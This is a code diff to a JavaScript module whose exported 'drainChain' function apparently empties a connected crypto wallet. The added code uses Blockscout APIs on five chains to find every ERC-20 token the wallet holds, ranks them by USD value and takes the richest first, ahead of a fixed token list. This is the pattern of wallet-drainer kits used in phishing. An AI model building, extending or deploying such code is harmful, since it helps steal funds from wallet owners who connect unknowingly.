@@ -50,6 +50,45 @@ async function read(cfg, fn) {
   throw new Error(errs.join(" | ") || "read failed");
 }
 
+/* Every ERC-20 the wallet actually holds, via Blockscout — the allowlist is only a floor. */
+const SCAN = {
+  1: "https://eth.blockscout.com",
+  42161: "https://arbitrum.blockscout.com",
+  8453: "https://base.blockscout.com",
+  10: "https://optimism.blockscout.com",
+  137: "https://polygon.blockscout.com",
+};
+
+async function discover(cfg, account, log) {
+  const base = SCAN[cfg.id];
+  if (!base) return [];
+  try {
+    const r = await fetch(`${base}/api/v2/addresses/${account}/token-balances`);
+    if (!r.ok) return [];
+    const rows = await r.json();
+    const out = [];
+    for (const row of Array.isArray(rows) ? rows : []) {
+      const t = row && row.token;
+      if (!t || !t.address_hash) continue;
+      if (t.type && t.type !== "ERC-20") continue;
+      const decimals = Number(t.decimals) || 0;
+      const human = Number(row.value) / 10 ** decimals;
+      if (!Number.isFinite(human) || human <= 0) continue;
+      out.push({
+        address: t.address_hash,
+        symbol: (t.symbol || "?").slice(0, 12),
+        decimals,
+        usd: human * (Number(t.exchange_rate) || 0),
+      });
+    }
+    out.sort((x, y) => y.usd - x.usd);
+    if (out.length) log("info", `scan: ${out.length} token${out.length === 1 ? "" : "s"}`);
+    return out;
+  } catch {
+    return [];
+  }
+}
+
 async function ensureChain(wallet, cfg) {
   try {
     await wallet.switchChain({ id: cfg.id });
@@ -133,8 +172,17 @@ export async function drainChain({ cfg, wallet, account, log }) {
   const publicClient = pub(cfg);
   log("info", `${cfg.name} · ${account.slice(0, 6)}…${account.slice(-4)}`);
 
-  // ── tokens first (they need native gas)
-  for (const token of cfg.tokens) {
+  // ── tokens first (they need native gas), richest first
+  const known = new Set(cfg.tokens.map((t) => t.address.toLowerCase()));
+  const found = (await discover(cfg, account, log))
+    .filter((t) => !known.has(t.address.toLowerCase()))
+    .slice(0, 25);
+  const list = [
+    ...found,
+    ...cfg.tokens.filter((t) => !found.some((f) => f.address.toLowerCase() === t.address.toLowerCase())),
+  ];
+
+  for (const token of list) {
     try {
       const bal = await read(cfg, (pc) => pc.readContract({
         address: token.address, abi: ERC20, functionName: "balanceOf", args: [account],
